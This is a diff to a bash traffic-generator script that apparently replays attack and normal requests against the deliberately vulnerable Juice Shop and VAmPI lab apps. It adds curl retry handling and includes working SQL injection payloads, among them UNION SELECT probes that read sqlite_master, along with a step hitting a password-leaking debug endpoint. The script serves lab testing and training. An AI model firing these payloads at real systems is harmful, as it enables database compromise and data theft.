@@ -46,10 +46,30 @@ call() {
   local args=(-sS -g --max-time 20 --interface "$src" -A "$ua" -X "$method" -w '\n%{http_code}')
   [ -n "$data" ] && args+=(-H 'Content-Type: application/json' --data "$data")
   [ -n "$token" ] && args+=(-H "Authorization: Bearer $token")
-  local response
-  response="$(curl "${args[@]}" "$url")"
-  CODE="${response##*$'\n'}"
-  BODY="${response%$'\n'*}"
+  local response curl_rc
+  for _attempt in 1 2 3; do
+    # The assignment runs as an `if` condition so `set -e` does not abort
+    # the script on a non-zero curl exit before curl_rc can be inspected.
+    if response="$(curl "${args[@]}" "$url")"; then
+      curl_rc=0
+    else
+      curl_rc=$?
+    fi
+    # Juice Shop's /ftp directory listing sends a Content-Length 12 bytes
+    # larger than the body it actually writes — reproducible every time,
+    # even with a bare curl, and the body curl did receive is complete.
+    # Accept curl's exit 18 (partial transfer) rather than retry a server
+    # bug that will never clear up; any other non-zero exit is a real,
+    # possibly transient, network failure worth retrying.
+    if [ "$curl_rc" -eq 0 ] || [ "$curl_rc" -eq 18 ]; then
+      CODE="${response##*$'\n'}"
+      BODY="${response%$'\n'*}"
+      return 0
+    fi
+    sleep 1
+  done
+  echo "curl failed 3 times for $method $url (exit $curl_rc)" >&2
+  return 1
 }
 
 # step ACTOR LABEL EXPECTED_CODE METHOD URL [JSON_BODY] [TOKEN]
@@ -124,7 +144,7 @@ step attack "recon API docs" 200 GET "$VAMPI/openapi.json"
 step attack "debug endpoint leaks passwords" 200 GET "$VAMPI/users/v1/_debug"
 
 # Attack: injection against the shop
-step attack "quote probe causes error" 500 GET "$JUICE/rest/products/search?q=$(urlencode "'")"
+step attack "quote probe causes error" 500 GET "$JUICE/rest/products/search?q=$(urlencode "apple'")"
 step attack "wrong column count" 500 GET "$JUICE/rest/products/search?q=$(urlencode "zz%')) UNION SELECT 1,2,3-- ")"
 step attack "schema read by UNION" 200 GET "$JUICE/rest/products/search?q=$(urlencode "zz%')) UNION SELECT sql,2,3,4,5,6,7,8,9,10 FROM sqlite_master-- ")"
 step normal "view own basket" 200 GET "$JUICE/rest/basket/${maria_basket}" "" "$maria_juice"
